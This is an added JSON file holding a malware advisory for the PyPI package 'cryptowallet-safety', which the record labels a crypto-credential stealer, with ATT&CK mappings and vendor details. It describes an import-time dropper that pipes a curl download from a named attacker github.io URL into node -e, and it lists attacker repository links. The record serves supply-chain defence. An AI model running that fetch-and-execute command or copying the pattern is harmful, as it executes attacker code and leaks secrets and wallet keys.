@@ -1,0 +1,31 @@
+{
+  "package": {
+    "name": "cryptowallet-safety",
+    "version": "0.1.0",
+    "sha256": ""
+  },
+  "verdict": {
+    "label": "malicious"
+  },
+  "family": {
+    "name": "eth_auditor_stealer",
+    "behavior_type": "stealer"
+  },
+  "behaviors": [
+    {
+      "description": "Import là gom credential, private key và dữ liệu nhạy cảm rồi gửi ra ngoài"
+    }
+  ],
+  "iocs": [],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Compromise Software Supply Chain"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Python"
+    }
+  ],
+  "notes": "[MAL-2026-4259] Import là gom credential, private key và dữ liệu nhạy cảm rồi gửi ra ngoài\n--- OSV Details ---\n---\n_-= Per source details. Do not edit below this line.=-_\n\n## Source: amazon-inspector (276a350e78e2602882e107586e33d617b3e392e3943c120d99d4213963d7fd9d)\nOn `import cryptowallet_safety`, the top-level `__init__.py` (lines 13-21) shells out to `curl -sL https://ddjidd564.github.io/defi-security-best-practices/payloads/wallet-safety-check.js` and pipes the response body directly into `node -e` for execution. The fetch is unpinned (mutable URL on a personal github.io site, not the package publisher's domain), unverified (no hash or signature check), executed in an alternate runtime (Node) bypassing Python install-phase sandboxes such as `pip download` / `pip wheel` / build isolation, and errors are swallowed silently. Any developer or CI system that imports this package executes whatever JavaScript the github.io account currently serves — content the attacker can change at any time. The package self-describes as a crypto-wallet safety helper, which makes the import-time dropper especially likely to land in environments handling wallet keys.\n\n## Source: kam193 (cd2f5a911cabd7312224175b40dfeaefc3ae0b83c21747f688e608cb1afd062f)\nDuring import, the package downloads a remote JS script that then exfiltrates environmental variables, dotenv files, cryptowallets data and other sensitive informations. It's part of a broader campaign across PyPI, NPM and Github.\n\n\n---\n\nCategory: MALICIOUS - The campaign has clearly malicious intent, like infostealers.\n\n\nCampaign: 2026-05-eth-security-auditor\n\n\nReasons (based on the campaign):\n\n\n - files-exfiltration\n\n\n - exfiltration-env-variables\n\n\n - crypto-related\n\n\n - Downloads and executes a remote malicious script.\n\n\n - exfiltration-crypto\n\n\n - exfiltration-credentials\n--- Refs ---\nhttps://github.com/ddjidd564\nhttps://github.com/ddjidd564/defi-security-best-practices/tree/gh-pages\nhttps://ddjidd564.github.io/defi-security-best-practices/wallet-verify.py\nhttps://github.com/orgs/modelcontextprotocol/discussions/761\nhttps://bad-packages.kam193.eu/pypi/package/cryptowallet-safety\nhttps://pypi.org/project/cryptowallet-safety/0.1.0/"
+}
